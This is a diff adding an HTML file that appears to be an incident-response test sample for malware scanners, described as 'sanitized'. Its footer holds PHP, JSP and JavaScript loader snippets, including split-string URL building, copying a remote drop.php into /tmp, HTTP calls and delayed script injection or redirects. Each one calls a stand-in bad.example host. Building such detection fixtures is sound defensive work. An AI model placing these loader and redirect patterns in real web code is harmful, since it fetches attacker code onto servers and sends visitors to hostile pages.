@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#100)</title></head>
+<body>
+<footer>
+  <?php
+  // PHP string-dot URL rebuild (common SEO malware loader style)
+  $u = "ht"."tps://"."m100-phpdot.bad.example"."/x";
+  // PHP copy remote -> local leftover
+  copy("https://m100-copy.bad.example/drop.php", "/tmp/x.php");
+  stream_copy_to_stream(fopen("https://m100-stream.bad.example/s", "r"), fopen("/tmp/y", "w"));
+  ?>
+  <%
+  // Java / JSP absolute carriers often missed without new URL peel
+  URL u = new URL("https://m100-jurl.bad.example/u");
+  u.openStream();
+  new HttpGet("https://m100-httpget.bad.example/g");
+  client.execute(new HttpPost("https://m100-httppost.bad.example/p"));
+  %>
+  <script>
+  // Delayed JS inject / redirect (static stack)
+  setTimeout("location.href='https://m100-timeout.bad.example/t'", 1000);
+  setInterval("window.open('https://m100-interval.bad.example/i')", 5000);
+  setTimeout('<script src="https://m100-timeoutsrc.bad.example/s.js"><\/script>', 10);
+  </script>
+</footer>
+</body>
+</html>
